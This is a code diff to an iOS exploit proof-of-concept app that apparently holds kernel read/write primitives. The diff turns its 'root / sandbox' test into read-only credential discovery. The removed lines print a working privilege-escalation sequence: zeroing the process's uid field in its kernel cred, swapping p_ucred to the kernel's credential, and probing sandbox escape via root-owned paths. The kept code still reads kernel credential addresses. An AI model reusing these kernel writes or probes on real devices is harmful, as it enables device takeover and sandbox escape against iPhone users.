@@ -238,7 +238,7 @@ static NSString *SystemValue(const char *name)
     self.pocButton.tintColor = UIColor.whiteColor;
     self.pocButton.titleLabel.font = [UIFont monospacedSystemFontOfSize:14
                                                                weight:UIFontWeightSemibold];
-    [self.pocButton setTitle:@"ROOT POC (CRED/SANDBOX)" forState:UIControlStateNormal];
+    [self.pocButton setTitle:@"CRED DISCOVERY (READ-ONLY)" forState:UIControlStateNormal];
     [self.pocButton addTarget:self action:@selector(runPoc)
              forControlEvents:UIControlEventTouchUpInside];
 
@@ -317,23 +317,42 @@ static NSString *SystemValue(const char *name)
 - (void)appendLogFile:(NSString *)line
 {
     if (!self.logPath || !line.length) return;
-    NSFileHandle *handle =
-        [NSFileHandle fileHandleForWritingAtPath:self.logPath];
-    if (handle == nil) {
-        [[NSFileManager defaultManager] createFileAtPath:self.logPath
-                                                contents:nil
-                                              attributes:nil];
-        handle = [NSFileHandle fileHandleForWritingAtPath:self.logPath];
+    @synchronized (self.logPath) {
+        NSFileHandle *handle =
+            [NSFileHandle fileHandleForWritingAtPath:self.logPath];
+        if (handle == nil) {
+            [[NSFileManager defaultManager] createFileAtPath:self.logPath
+                                                    contents:nil
+                                                  attributes:nil];
+            handle = [NSFileHandle fileHandleForWritingAtPath:self.logPath];
+        }
+        if (handle == nil) return;
+        @try {
+            [handle seekToEndOfFile];
+            [handle writeData:[[line stringByAppendingString:@"\n"]
+                                  dataUsingEncoding:NSUTF8StringEncoding]];
+        } @catch (id exception) {
+        } @finally {
+            [handle closeFile];
+        }
     }
-    if (handle == nil) return;
-    @try {
-        [handle seekToEndOfFile];
-        [handle writeData:[[line stringByAppendingString:@"\n"]
-                              dataUsingEncoding:NSUTF8StringEncoding]];
-    } @catch (id exception) {
-    } @finally {
-        [handle closeFile];
-    }
+}
+
+// Synchronous, per-line append used while a kernel write or read is in
+// flight: if a step ever panics, the log already contains everything up
+// to that step instead of relying on a delayed UI flush.
+- (void)appendDurable:(NSString *)line
+{
+    [self appendLogFile:line];
+}
+
+- (void)appendUIOnly:(NSString *)line
+{
+    if (!line.length) return;
+    dispatch_async(dispatch_get_main_queue(), ^{
+        self.output.text = [self.output.text stringByAppendingFormat:@"%@\n", line];
+        [self.output scrollRangeToVisible:NSMakeRange(self.output.text.length, 0)];
+    });
 }
 
 - (void)appendNow:(NSString *)line
@@ -457,7 +476,8 @@ static NSString *SystemValue(const char *name)
         NSMutableArray<NSString *> *report = [NSMutableArray array];
         void (^emit)(NSString *) = ^(NSString *line) {
             [report addObject:line];
-            [self append:line];
+            [self appendDurable:line];
+            [self appendUIOnly:line];
         };
         krw_log_block_t logger = ^(NSString *line) { [self appendLog:line]; };
         emit(@"== KERNEL PEEK ==");
@@ -615,14 +635,15 @@ static NSString *SystemValue(const char *name)
         NSMutableArray<NSString *> *report = [NSMutableArray array];
         void (^emit)(NSString *) = ^(NSString *line) {
             [report addObject:line];
-            [self append:line];
+            [self appendDurable:line];
+            [self appendUIOnly:line];
         };
         void (^done)(int) = ^(int status) {
-            [self writeReportFile:report name:@"root-poc.txt"];
-            [self finishExternal:@"ROOT POC" status:status];
+            [self writeReportFile:report name:@"cred-discovery.txt"];
+            [self finishExternal:@"CRED DISCOVERY" status:status];
         };
         krw_log_block_t logger = ^(NSString *line) { [self appendLog:line]; };
-        emit(@"== ROOT / SANDBOX POC ==");
+        emit(@"== CRED / SANDBOX DISCOVERY (READ-ONLY) ==");
         int status = [self ensureReadyWithLogger:logger];
         if (status != KRWStatusOK) {
             emit([NSString stringWithFormat:@"init failed: %@",
@@ -775,11 +796,8 @@ static NSString *SystemValue(const char *name)
             @"kernproc proc_ro=%#llx cred=%#llx (uid/ruid 0: %@)",
             kproc_ro, kcred, kcredOK ? @"yes" : @"no"]);
 
-        BOOL canCredMax = kcredOK && kcred > mycred;
-        BOOL credSwapped = NO;
         emit([NSString stringWithFormat:
-            @"ordering: mycred=%#llx kerncred=%#llx (no-zero max-write %@)",
-            mycred, kcred, canCredMax ? @"possible" : @"not possible"]);
+            @"ordering: mycred=%#llx kerncred=%#llx", mycred, kcred]);
 
         if (bulk) {
             int closeStatus = krw_kread_bulk_session_end();
@@ -787,83 +805,21 @@ static NSString *SystemValue(const char *name)
                                             : @"bulk read session: close FAILED");
         }
 
-        emit(@"-- write stage (slow; several minutes) --");
-        BOOL rootOK = NO;
-        uint64_t uidTarget = mycred + kCredUid;
+        // Write stage intentionally removed. On iOS 27 (A14+ with SPTM) the
+        // cred zone, proc_ro zone and mac-label zone are mapped read-only:
+        // a previous build's kzero64 write to cred+0x18 took a permission
+        // fault in the SPTM RO submap (data abort, FAR = cred+0x18) and
+        // panicked. Both candidate targets below live in that RO region, so
+        // no kernel store from this app can change them without an SPTM
+        // bypass. Everything above is read-only and safe to re-run.
+        emit(@"-- write stage: disabled (SPTM read-only zone) --");
         emit([NSString stringWithFormat:
-            @"write 1: kzero64 uid/ruid qword @%#llx", uidTarget]);
-        int ws = krw_kzero64(uidTarget);
-        if (ws != KRWStatusOK) {
-            emit([NSString stringWithFormat:@"kzero64 failed: %@",
-                  krw_last_error()]);
-        } else {
-            uid_t ru = getuid();
-            uid_t eu = geteuid();
-            emit([NSString stringWithFormat:
-                @"after kzero64: getuid()=%u geteuid()=%u",
-                (unsigned)ru, (unsigned)eu]);
-            rootOK = (ru == 0 && eu == 0);
-        }
-
-        if (canCredMax) {
-            uint64_t credTarget = procro + credOffset;
-            emit([NSString stringWithFormat:
-                @"write 2: kmax64 proc_ro->p_ucred @%#llx <- %#llx",
-                credTarget, kcred]);
-            int ls = krw_kmax64(credTarget, kcred);
-            if (ls == KRWStatusOK) {
-                uint64_t cv = 0;
-                if (KRead64(credTarget, &cv) && cv == kcred) {
-                    credSwapped = YES;
-                    emit([NSString stringWithFormat:
-                        @"p_ucred readback=%#llx (match); getuid()=%u geteuid()=%u",
-                        cv, (unsigned)getuid(), (unsigned)geteuid()]);
-                } else {
-                    emit([NSString stringWithFormat:
-                        @"p_ucred readback=%#llx (MISMATCH)", cv]);
-                }
-            } else {
-                emit([NSString stringWithFormat:@"kmax64 p_ucred failed: %@",
-                      krw_last_error()]);
-            }
-        } else {
-            emit(@"write 2: sandbox swap SKIPPED (kernproc cred pointer is not numerically above ours; refusing a transient-zero write on a live pointer)");
-        }
-
-        emit(@"-- after --");
-        emit([NSString stringWithFormat:@"getuid()=%u geteuid()=%u",
+            @"cred=%#llx uid/ruid@%#llx proc_ro->p_ucred@%#llx (both in RO submap; writes would fault)",
+            mycred, mycred + kCredUid, procro + credOffset]);
+        emit(@"not attempted: kzero64 on cred uid/ruid, kmax64 on p_ucred (previous build panicked on write 1)");
+        emit([NSString stringWithFormat:@"SUMMARY discovery=PASS write_stage=DISABLED getuid=%u geteuid=%u",
               (unsigned)getuid(), (unsigned)geteuid()]);
-        emit(ProbeOpen(@"/private/var/root"));
-        emit(ProbeDir(@"/private/var/mobile/Containers/Data/Application"));
-        emit(ProbeOpen(@"/private/var/mobile/Library/Preferences/.GlobalPreferences.plist"));
-        emit(ProbeWrite(@"/private/var/root/terminus-root-poc.txt"));
-
-        BOOL containerOK = ProbeDirOK(@"/private/var/mobile/Containers/Data/Application");
-        BOOL sandboxOK = containerOK || ProbeWriteOK(@"/private/var/root/terminus-root-poc.txt");
-        emit([NSString stringWithFormat:
-            @"sandbox probe: containers=%@ root_file=%@",
-            containerOK ? @"OK" : @"denied",
-            ProbeWriteOK(@"/private/var/root/terminus-root-poc.txt") ? @"OK" : @"denied"]);
-
-        if (rootOK && !credSwapped) {
-            emit([NSString stringWithFormat:
-                @"restore: write uid/ruid qword back to %#llx", uidq]);
-            int rs = krw_kwritebuf(uidTarget, &uidq, sizeof(uidq));
-            if (rs == KRWStatusOK) {
-                emit([NSString stringWithFormat:
-                    @"restored: getuid()=%u geteuid()=%u",
-                    (unsigned)getuid(), (unsigned)geteuid()]);
-            } else {
-                emit([NSString stringWithFormat:@"restore failed: %@",
-                      krw_last_error()]);
-            }
-        }
-
-        emit([NSString stringWithFormat:@"SUMMARY root=%@ sandbox=%@",
-              rootOK ? @"PASS" : @"NO", sandboxOK ? @"PASS" : @"NO"]);
-        int finalStatus = (rootOK || sandboxOK) ? KRWStatusOK
-                                                : KRWStatusVerificationFailed;
-        done(finalStatus);
+        done(KRWStatusOK);
     });
 }
 
